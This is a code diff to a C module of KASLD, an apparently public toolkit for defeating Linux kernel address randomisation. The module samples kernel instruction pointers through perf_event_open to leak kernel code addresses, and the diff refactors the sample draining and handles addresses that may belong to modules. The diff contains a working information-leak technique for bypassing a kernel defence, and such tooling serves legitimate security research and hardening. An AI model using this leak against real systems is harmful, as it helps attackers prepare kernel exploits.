@@ -1,8 +1,12 @@
 // This file is part of KASLD - https://github.com/bcoles/kasld
 //
 // Upper-bound the kernel image base by sampling kernel instruction pointers:
-// the lowest sampled text address is >= _text, so it is a sound ceiling on the
+// the lowest sampled image address is >= _text, so it is a sound ceiling on the
 // base (emitted as an interior sample; range_from_interior derives the bound)
+//
+// A sampled address may also belong to a module, a BPF program or an ftrace
+// trampoline. Where those share the text window with the image, the address is
+// emitted as a member of the window only, and shapes the likely range alone.
 //
 // Largely based on original code by lizzie:
 // https://blog.lizzie.io/kaslr-and-perf.html
@@ -11,11 +15,13 @@
 // - kernel.perf_event_paranoid < 2
 //
 // Leak primitive:
-//   Data leaked:      kernel text virtual addresses (sampled instruction
-//   pointers) Kernel subsystem: kernel/events — perf_event_open syscall Data
-//   structure:   struct perf_event → sample IP (instruction pointer) Address
-//   type:     virtual (kernel text) Method:           parsed (perf event
-//   sampling) Status:           gated by design (perf_event_paranoid)
+//   Data leaked:      kernel code virtual addresses (sampled instruction
+//                     pointers)
+//   Kernel subsystem: kernel/events — perf_event_open syscall
+//   Data structure:   struct perf_event → sample IP (instruction pointer)
+//   Address type:     virtual (kernel text, or a module's)
+//   Method:           parsed (perf event sampling)
+//   Status:           gated by design (perf_event_paranoid)
 //   Access check:     perf_event_open() checks perf_event_paranoid; requires
 //                     CAP_PERFMON or CAP_SYS_ADMIN
 //   Source:
@@ -51,7 +57,10 @@
 KASLD_EXPLAIN(
     "Uses the perf_event_open() syscall to sample kernel instruction "
     "pointers during system calls. Each sample reports a raw kernel "
-    "text virtual address and is a sound upper bound on the image base. "
+    "code address, and the lowest one in the kernel image is a sound upper "
+    "bound on the image base. Where modules can share the image's address "
+    "range, a sample may be a module's, so it feeds the speculative (likely) "
+    "result only. "
     "On large-page architectures (KASLR alignment >= 2 MiB), flooring the "
     "lowest sample to the KASLR grid yields a speculative base guess: it "
     "hits the true base when the sampler caught the base slot, or sits one "
@@ -80,6 +89,58 @@ KASLD_META("method:parsed\n"
 #define TARGET_SAMPLES 100
 #define POLL_MS_PER_ROUND 200
 #define MAX_ROUNDS 50
+
+/* What the ring has yielded so far. */
+struct ip_acc {
+  unsigned long lowest; /* lowest address in the text window; 0 = none yet */
+  size_t samples;       /* every sample read, in the window or not */
+};
+
+/* Drain the ring, folding each sampled address into the accumulator. An address
+ * outside the text window says nothing about the image, and is not allowed to
+ * displace one inside it. */
+static void drain_samples(struct perf_event_mmap_page *meta, const char *ring,
+                          size_t ring_size, struct ip_acc *acc) {
+  /* Volatile read of meta->data_head + explicit ACQUIRE fence, rather
+   * than __atomic_load_n on the u64: on 32-bit arches the latter emits a
+   * libatomic call (__atomic_load_8) that musl does not provide. The data
+   * value is monotonic so a torn read on 32-bit is bounded — at worst it
+   * read a value larger than the real head and the inner-loop bounds
+   * checks reject the partial record. The volatile pointer matches the
+   * struct field's exact type (__u64) so strict-aliasing rules hold. */
+  uint64_t head = *(volatile __u64 *)&meta->data_head;
+  __atomic_thread_fence(__ATOMIC_ACQUIRE);
+  uint64_t tail = meta->data_tail;
+
+  while (tail < head) {
+    struct perf_event_header header;
+    if (head - tail < sizeof(header))
+      break;
+    kasld_ring_copy(ring, ring_size, tail, &header, sizeof(header));
+    if (header.size < sizeof(header) || header.size > 1024)
+      break;
+    if (head - tail < header.size)
+      break;
+
+    /* Record layout for sample_type=PERF_SAMPLE_IP:
+     *   { struct perf_event_header header; u64 ip; } */
+    if (header.type == PERF_RECORD_SAMPLE &&
+        header.size >= sizeof(header) + 8) {
+      uint64_t ip64;
+      kasld_ring_copy(ring, ring_size, tail + sizeof(header), &ip64, 8);
+      unsigned long ip = kasld_addr_fits(ip64) ? (unsigned long)ip64 : 0;
+      if (ip != 0 && kasld_addr_is_kernel_text(ip) &&
+          (acc->lowest == 0 || ip < acc->lowest))
+        acc->lowest = ip;
+      acc->samples++;
+    }
+    /* PERF_RECORD_THROTTLE / UNTHROTTLE / LOST and anything else: skip. */
+    tail += header.size;
+  }
+
+  __atomic_thread_fence(__ATOMIC_RELEASE);
+  *(volatile __u64 *)&meta->data_tail = tail;
+}
 
 static unsigned long get_kernel_addr_perf(int *exit_hint) {
   *exit_hint = 0;
@@ -164,53 +225,14 @@ static unsigned long get_kernel_addr_perf(int *exit_hint) {
   struct perf_event_mmap_page *meta = base;
   const char *ring = (const char *)base + page_size;
 
-  size_t num_samples = 0;
-  unsigned long min_addr = ~0UL;
+  struct ip_acc acc = {0, 0};
   struct pollfd pfd = {.fd = fd, .events = POLLIN};
 
-  for (int round = 0; round < MAX_ROUNDS && num_samples < TARGET_SAMPLES;
+  for (int round = 0; round < MAX_ROUNDS && acc.samples < TARGET_SAMPLES;
        round++) {
     if (poll(&pfd, 1, POLL_MS_PER_ROUND) <= 0)
       break;
-
-    /* Volatile read of meta->data_head + explicit ACQUIRE fence, rather
-     * than __atomic_load_n on the u64: on 32-bit arches the latter emits a
-     * libatomic call (__atomic_load_8) that musl does not provide. The data
-     * value is monotonic so a torn read on 32-bit is bounded — at worst it
-     * read a value larger than the real head and the inner-loop bounds
-     * checks reject the partial record. The volatile pointer matches the
-     * struct field's exact type (__u64) so strict-aliasing rules hold. */
-    uint64_t head = *(volatile __u64 *)&meta->data_head;
-    __atomic_thread_fence(__ATOMIC_ACQUIRE);
-    uint64_t tail = meta->data_tail;
-
-    while (tail < head) {
-      struct perf_event_header header;
-      if (head - tail < sizeof(header))
-        break;
-      kasld_ring_copy(ring, ring_size, tail, &header, sizeof(header));
-      if (header.size < sizeof(header) || header.size > 1024)
-        break;
-      if (head - tail < header.size)
-        break;
-
-      if (header.type == PERF_RECORD_SAMPLE) {
-        /* Record layout for sample_type=PERF_SAMPLE_IP:
-         *   { struct perf_event_header header; u64 ip; } */
-        if (header.size >= sizeof(header) + 8) {
-          uint64_t ip;
-          kasld_ring_copy(ring, ring_size, tail + sizeof(header), &ip, 8);
-          if (ip < min_addr)
-            min_addr = (unsigned long)ip;
-          num_samples++;
-        }
-      }
-      /* PERF_RECORD_THROTTLE / UNTHROTTLE / LOST and anything else: skip. */
-      tail += header.size;
-    }
-
-    __atomic_thread_fence(__ATOMIC_RELEASE);
-    *(volatile __u64 *)&meta->data_tail = tail;
+    drain_samples(meta, ring, ring_size, &acc);
   }
 
   ioctl(fd, PERF_EVENT_IOC_DISABLE, 0);
@@ -219,10 +241,30 @@ static unsigned long get_kernel_addr_perf(int *exit_hint) {
   kill(child, SIGKILL);
   waitpid(child, NULL, 0);
 
-  if (kasld_addr_is_kernel_text(min_addr))
-    return min_addr;
+  return acc.lowest;
+}
 
-  return 0;
+/* State the lowest sampled address, as what it is known to be.
+ *
+ * In the image, it is image_base + offset with offset >= 0 (the offset of
+ * whatever function the syscall path happened to touch lowest), so it is a
+ * sound upper bound on the base. It is emitted raw, as an interior sample;
+ * range_from_interior derives the C_UPPER_BOUND on Q_VIRT_IMAGE_BASE.
+ *
+ * An address that may be a module's is no such bound: on several architectures
+ * the modules sit below the image. */
+static void state_lowest(unsigned long addr) {
+  enum kasld_region region = kasld_addr_classify_code(addr);
+
+  if (region == REGION_KERNEL_TEXT_BAND)
+    kasld_found("lowest leaked kernel code address: 0x%lx (kernel or module)",
+                addr);
+  else
+    kasld_found(
+        "lowest leaked kernel-text address: 0x%lx (upper bound on base)", addr);
+  kasld_result_sample(KASLD_TYPE_VIRT, region, addr, NULL, CONF_PARSED);
+
+  kasld_perf_bracket_base(addr);
 }
 
 int main(void) {
@@ -239,19 +281,6 @@ int main(void) {
     return exit_hint; /* 0 = no_result; else NOPERM/UNAVAILABLE */
   }
 
-  /* The lowest sampled IP is an address INSIDE the kernel text, not the image
-   * base: it equals image_base + offset with offset >= 0 (the offset of
-   * whatever function the syscall path happened to touch lowest). So it is a
-   * SOUND upper bound on the base — image_base <= sample — on EVERY arch. Emit
-   * it as an interior sample; range_from_interior turns the raw sample into a
-   * sound C_UPPER_BOUND on Q_VIRT_IMAGE_BASE. CONF_PARSED: the IP is a
-   * parsed-certain kernel-text address. */
-  kasld_found("lowest leaked kernel-text address: %lx (upper bound on base)",
-              addr);
-  kasld_result_sample(KASLD_TYPE_VIRT, REGION_KERNEL_TEXT, addr, NULL,
-                      CONF_PARSED);
-
-  kasld_perf_bracket_base(addr);
-
+  state_lowest(addr);
   return 0;
 }
